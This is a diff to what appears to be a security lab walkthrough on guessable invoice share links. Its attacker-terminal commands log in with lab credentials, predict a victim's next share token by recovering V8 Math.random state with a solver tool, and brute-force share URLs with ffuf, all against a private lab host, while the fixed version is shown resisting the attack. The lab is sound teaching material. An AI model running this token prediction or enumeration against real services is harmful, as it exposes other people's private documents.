@@ -44,7 +44,7 @@ Five hex strings of up to 14 digits. `v8-random.py` hands them to the z3 solver,
 state, and runs it forward. Erik has not shared anything yet:
 
 ```attacker-terminal
-P=$(/opt/tools/v8-random.py $T | head -1) && echo "Erik's next share link: share/$P"
+P=$(/opt/tools/v8-random.py $T | head -1) && [ -n "$P" ] && echo "Erik's next share link: share/$P"
 ```
 
 Now Erik shares his invoice:
@@ -102,13 +102,13 @@ Erik's shared invoice again. A secure generator does not help when it is asked f
 curl -s -o /dev/null -c ~/fixed.jar -d customer=anna.berg -d secret=midsommar-pole-7 http://10.68.0.12:3000/v/random-share-link/fixed/login && T=$(for i in 1 2 3 4 5; do curl -s -b ~/fixed.jar -X POST http://10.68.0.12:3000/v/random-share-link/fixed/invoices/NV-2021-0192/share | grep -o 'share/[^"<]*' | cut -d/ -f2; done) && echo $T && /opt/tools/v8-random.py $T
 ```
 
-Five 22-character tokens, and `no state found`. Erik shares, and the feature still works:
+Five 22-character tokens, and `no state found`. Erik shares:
 
 ```victim-bot
 erik-shares-invoice
 ```
 
-His link is on the trace strip, 22 characters, and it opens his invoice for his accountant. The same sweep:
+His link is on the trace strip, 22 characters: the feature still works. The same sweep:
 
 ```attacker-terminal
 ffuf -s -w /opt/wordlists/hex4.txt -u http://10.68.0.12:3000/v/random-share-link/fixed/share/FUZZ -mr 'Erik Lund' | /opt/tools/use-cookie.py random-share-link/fixed
